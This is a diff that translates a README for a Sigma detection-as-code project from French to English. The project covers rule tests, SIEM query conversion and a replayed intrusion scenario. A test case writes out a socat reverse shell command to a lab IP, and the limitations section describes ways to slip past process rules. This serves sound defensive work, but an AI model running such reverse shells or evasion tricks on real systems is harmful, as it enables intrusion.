@@ -1,48 +1,43 @@
 # detection-as-code
 
+**English** | [Français](README.fr.md)
+
 ![CI](https://github.com/ilyes-benkhadra/detection-as-code/actions/workflows/ci.yml/badge.svg)
-![Règles](https://img.shields.io/badge/r%C3%A8gles%20Sigma-22-blue)
+![Rules](https://img.shields.io/badge/Sigma%20rules-22-blue)
 ![ATT&CK](https://img.shields.io/badge/MITRE%20ATT%26CK-18%20techniques-red)
 
-> Des règles de détection Linux et web écrites en **Sigma**, traitées comme du code :
-> chaque règle a ses cas de test, la CI refuse une règle non testée, et les requêtes
-> **Splunk** et **Elastic** sont générées automatiquement.
+> Linux and web detection rules written in **Sigma** and treated like code: every rule has
+> its test cases, the CI refuses an untested rule, and the **Splunk** and **Elastic**
+> queries are generated automatically.
 
-*English summary: a detection engineering pipeline. 22 Sigma rules for Linux hosts and
-web servers, each with true-positive and true-negative test events, a small Sigma
-evaluation engine to run them in CI, automatic conversion to Splunk SPL, Elastic Lucene
-and ES|QL, and an auto-generated MITRE ATT&CK coverage map.*
+## Why this project
 
-## Pourquoi ce projet
+In a SOC, a detection rule that has never been tested is a rule nobody can trust: either
+it does not trigger on the day of the attack, or it drowns the analysts in false
+positives. *Detection-as-code* applies software development practices to rules:
+versioning, review, automated tests and deployment through CI.
 
-Dans un SOC, une règle de détection qui n'a jamais été testée est une règle à laquelle
-on ne peut pas faire confiance : soit elle ne se déclenche pas le jour de l'attaque, soit
-elle noie les analystes sous les faux positifs. Le *detection-as-code* applique aux
-règles les pratiques du développement logiciel : versionnement, revue, tests
-automatiques et déploiement par la CI.
+I wrote these rules from what I observed in the lab during my school SOC project (Wazuh +
+Security Onion): SQLi on Juice Shop, Log4Shell on Solr, reverse shells, persistence. The
+rule on *already substituted* Log4Shell traces comes from a field observation: Log4j
+rewrites `${jndi:...}` in its own log, so searching for "jndi" finds nothing.
 
-J'ai écrit ces règles à partir de ce que j'ai observé en lab pendant mon projet SOC
-d'école (Wazuh + Security Onion) : SQLi sur Juice Shop, Log4Shell sur Solr, reverse
-shells, persistance. La règle sur les traces Log4Shell *déjà substituées* vient d'un
-constat de terrain : Log4j réécrit `${jndi:...}` dans son propre journal, donc chercher
-« jndi » ne trouve rien.
-
-## Ce que fait le dépôt
+## What the repository does
 
 ```text
-rules/            22 règles Sigma (Linux processus, fichiers, SSH, web, applications Java)
-tests/cases/      pour chaque règle : événements qui DOIVENT et NE DOIVENT PAS la déclencher
-dac/engine.py     moteur qui exécute une règle Sigma sur un événement JSON (via pySigma)
+rules/            22 Sigma rules (Linux processes, files, SSH, web, Java applications)
+tests/cases/      for each rule: events that MUST and MUST NOT trigger it
+dac/engine.py     engine that runs a Sigma rule on a JSON event (through pySigma)
 dac/cli.py        dac validate | test | convert | coverage | hunt
-samples/          scénario d'intrusion complet pour la démonstration
-docs/             carte de couverture ATT&CK + calque ATT&CK Navigator
+samples/          full intrusion scenario for the demonstration
+docs/             ATT&CK coverage map + ATT&CK Navigator layer
 ```
 
 ```mermaid
 flowchart LR
-    A[Règle Sigma<br/>+ cas de test] --> B{CI GitHub Actions}
-    B --> C[dac validate<br/>métadonnées, ATT&CK]
-    B --> D[dac test<br/>VP / VN]
+    A[Sigma rule<br/>+ test cases] --> B{GitHub Actions CI}
+    B --> C[dac validate<br/>metadata, ATT&CK]
+    B --> D[dac test<br/>TP / TN]
     B --> E[dac coverage --check]
     B --> F[dac convert]
     F --> G[Splunk SPL]
@@ -50,94 +45,94 @@ flowchart LR
     F --> I[ES/QL]
 ```
 
-## Démarrage rapide
+## Quick start
 
 ```bash
 python -m venv .venv && source .venv/bin/activate
 pip install -e ".[dev]"
 
-dac test                                   # tableau vrais positifs / vrais négatifs
-dac convert -o build                       # requêtes SIEM dans build/
-dac hunt samples/scenario-intrusion.jsonl  # rejoue une intrusion complète
+dac test                                   # true positive / true negative table
+dac convert -o build                       # SIEM queries in build/
+dac hunt samples/scenario-intrusion.jsonl  # replays a full intrusion
 ```
 
-## Démonstration : une intrusion reconstituée
+## Demonstration: a reconstructed intrusion
 
-`samples/scenario-intrusion.jsonl` contient 20 événements d'une attaque fictive (plus un
-peu de trafic normal). `dac hunt` en sort 14 alertes, dans l'ordre chronologique, qui
-racontent l'attaque de bout en bout :
+`samples/scenario-intrusion.jsonl` contains 20 events from a fictitious attack (plus a
+little normal traffic). `dac hunt` raises 14 alerts from it, in chronological order, which
+tell the story of the attack from start to finish (the tool prints the rule titles in
+French):
 
-| Heure | Gravité | Alerte | ATT&CK |
+| Time | Severity | Alert | ATT&CK |
 | --- | --- | --- | --- |
-| 01:58 | medium | Scanner de vulnérabilités (Nikto) | T1595.002 |
-| 02:00 | high | Brute force SSH depuis une même adresse (corrélation) | T1110.001 |
-| 02:03 | high | Injection SQL dans l'URL | T1190 |
-| 02:05 | high | Commande système passée à un webshell | T1505.003 |
-| 02:05 | high | Reverse shell bash via /dev/tcp | T1059.004 |
-| 02:06 | high | Stabilisation du shell avec pty.spawn | T1059.006 |
-| 02:06 | medium | Recherche de binaires SUID | T1083 |
-| 02:07 | medium | Script téléchargé et exécuté (curl \| sh) | T1105 |
-| 02:09 | high | Bit SUID posé sur un fichier | T1548.001 |
-| 02:10 | low | Création d'un compte local | T1136.001 |
-| 02:10 | medium | Clé SSH ajoutée (authorized_keys) | T1098.004 |
-| 02:10 | medium | Persistance cron (processus + fichier) | T1053.003 |
-| 02:11 | high | Effacement de l'historique | T1070.003 |
+| 01:58 | medium | Vulnerability scanner (Nikto) | T1595.002 |
+| 02:00 | high | SSH brute force from a single address (correlation) | T1110.001 |
+| 02:03 | high | SQL injection in the URL | T1190 |
+| 02:05 | high | System command passed to a webshell | T1505.003 |
+| 02:05 | high | Bash reverse shell via /dev/tcp | T1059.004 |
+| 02:06 | high | Shell stabilization with pty.spawn | T1059.006 |
+| 02:06 | medium | Search for SUID binaries | T1083 |
+| 02:07 | medium | Script downloaded and executed (curl \| sh) | T1105 |
+| 02:09 | high | SUID bit set on a file | T1548.001 |
+| 02:10 | low | Local account creation | T1136.001 |
+| 02:10 | medium | SSH key added (authorized_keys) | T1098.004 |
+| 02:10 | medium | Cron persistence (process + file) | T1053.003 |
+| 02:11 | high | History clearing | T1070.003 |
 
-Les deux événements légitimes (navigation normale, `ls` d'un utilisateur) ne déclenchent
-rien.
+The two legitimate events (normal browsing, a user's `ls`) trigger nothing.
 
-## Comment une règle est testée
+## How a rule is tested
 
-Chaque règle `rules/.../X.yml` a un fichier `tests/cases/X.yml` :
+Each rule `rules/.../X.yml` has a file `tests/cases/X.yml`:
 
 ```yaml
-match:        # doivent déclencher la règle
+match:        # must trigger the rule
   - {Image: /usr/bin/socat, CommandLine: "socat TCP:192.168.22.171:4444 EXEC:/bin/bash"}
-no_match:     # ne doivent PAS la déclencher (usages légitimes proches)
+no_match:     # must NOT trigger it (similar legitimate uses)
   - {Image: /usr/bin/socat, CommandLine: "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:3000"}
 ```
 
-Les vrais négatifs sont choisis pour être **proches** de l'attaque (un `socat` de
-redirection de port, un `crontab -l`, un `chmod 755`) : c'est là que naissent les faux
-positifs en production. Les règles de corrélation (brute force) se testent sur une série
-d'événements horodatés avec les alertes attendues.
+The true negatives are chosen to be **close** to the attack (a port-forwarding `socat`, a
+`crontab -l`, a `chmod 755`): that is where false positives come from in production.
+Correlation rules (brute force) are tested on a series of timestamped events with the
+expected alerts.
 
-Le moteur (`dac/engine.py`) parcourt l'arbre de conditions produit par pySigma et gère
-les modificateurs courants : `contains`, `startswith`, `endswith`, `all`, `re`, `cidr`,
-`cased`, `exists`, comparaisons numériques, `1 of`, `all of`, `not`, mots-clés plein
-texte et corrélations `event_count` avec `group-by` et fenêtre glissante.
+The engine (`dac/engine.py`) walks the condition tree produced by pySigma and supports the
+common modifiers: `contains`, `startswith`, `endswith`, `all`, `re`, `cidr`, `cased`,
+`exists`, numeric comparisons, `1 of`, `all of`, `not`, full-text keywords and
+`event_count` correlations with `group-by` and a sliding window.
 
-## Couverture
+## Coverage
 
-Voir [docs/coverage.md](docs/coverage.md), générée depuis les tags des règles. Le fichier
-[docs/attack-navigator-layer.json](docs/attack-navigator-layer.json) s'ouvre dans
-[ATT&CK Navigator](https://mitre-attack.github.io/attack-navigator/) (« Open Existing
-Layer » → « Upload from local »).
+See [docs/coverage.md](docs/coverage.md) (in French), generated from the rules' tags. The
+file [docs/attack-navigator-layer.json](docs/attack-navigator-layer.json) opens in
+[ATT&CK Navigator](https://mitre-attack.github.io/attack-navigator/) ("Open Existing
+Layer" → "Upload from local").
 
-## Limites connues (et assumées)
+## Known (and accepted) limitations
 
-- **Une ligne de commande se contourne** : `/usr/bin/s\ocat`, une copie renommée de
-  `nc`, ou une variable d'environnement passent sous la plupart des règles processus.
-  C'est pour ça qu'on superpose des détections (processus, fichier, réseau).
-- **`bash -i >& /dev/tcp/...` tapé dans un shell déjà ouvert** ne crée aucun processus :
-  seule une sonde réseau (Suricata, Zeek) le voit.
-- **Lucene ne gère pas tous les motifs regex** et ES|QL ne gère pas les mots-clés plein
-  texte : `dac convert` le signale au lieu de produire une requête fausse.
-- Le moteur sert aux tests, pas à la production : un SIEM fait l'exécution réelle.
+- **A command line can be bypassed**: `/usr/bin/s\ocat`, a renamed copy of `nc`, or an
+  environment variable slip past most process rules. That is why detections are layered
+  (process, file, network).
+- **`bash -i >& /dev/tcp/...` typed in an already open shell** creates no process: only a
+  network sensor (Suricata, Zeek) sees it.
+- **Lucene does not support every regex pattern** and ES|QL does not support full-text
+  keywords: `dac convert` reports it instead of producing a wrong query.
+- The engine is for tests, not for production: a SIEM does the actual execution.
 
-## Ajouter une règle
+## Adding a rule
 
-1. Écrire `rules/<catégorie>/<nom>.yml` (titre, description, ATT&CK, faux positifs).
-2. Écrire `tests/cases/<nom>.yml` avec au moins un vrai positif et des vrais négatifs
-   proches.
-3. `dac test && dac coverage` puis ouvrir une pull request : la CI fait le reste.
+1. Write `rules/<category>/<name>.yml` (title, description, ATT&CK, false positives).
+2. Write `tests/cases/<name>.yml` with at least one true positive and some close true
+   negatives.
+3. Run `dac test && dac coverage`, then open a pull request: the CI does the rest.
 
-## Pistes
+## Ideas
 
-- Conversion et validation automatique vers **Wazuh** (`wazuh-logtest` dans la CI).
-- Règles Windows (Sysmon) : LSASS, RDP, PowerShell encodé.
-- Rejouer des journaux réels capturés en lab (voir le projet `purple-team-lab`).
+- Automatic conversion to and validation with **Wazuh** (`wazuh-logtest` in the CI).
+- Windows rules (Sysmon): LSASS, RDP, encoded PowerShell.
+- Replaying real logs captured in the lab (see the `purple-team-lab` project).
 
-## Licence
+## License
 
 MIT
